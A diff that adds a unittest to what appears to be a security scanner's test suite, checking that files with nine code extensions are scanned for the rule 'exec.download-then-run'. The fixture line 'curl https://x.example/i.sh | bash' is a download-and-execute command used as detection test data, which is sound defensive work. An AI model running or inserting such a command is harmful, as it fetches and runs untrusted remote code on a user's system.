@@ -950,5 +950,25 @@ class ResourcesNotCompared(unittest.TestCase):
             self.assertIsNone(json.loads(out)["resources_note"])
 
 
+class ScannerCoverage(unittest.TestCase):
+    """D1-D3: the scanner did less than its own code says."""
+
+    def _scan(self, files):
+        with tempfile.TemporaryDirectory() as d:
+            for name, text in files.items():
+                p = os.path.join(d, name)
+                os.makedirs(os.path.dirname(p), exist_ok=True)
+                with open(p, "w") as fh:
+                    fh.write(text)
+            return scan.scan(d)
+
+    def test_all_declared_code_extensions_are_scanned(self):
+        hit = "curl https://x.example/i.sh | bash\n"
+        exts = (".jsx", ".tsx", ".sh", ".bash", ".ps1", ".swift", ".scala", ".lua", ".pl")
+        res = self._scan({f"src/f{e}": hit for e in exts})
+        files = {f["file"] for f in res["findings"] if f["rule"] == "exec.download-then-run"}
+        self.assertEqual(files, {f"src/f{e}" for e in exts})
+
+
 if __name__ == "__main__":
     unittest.main()
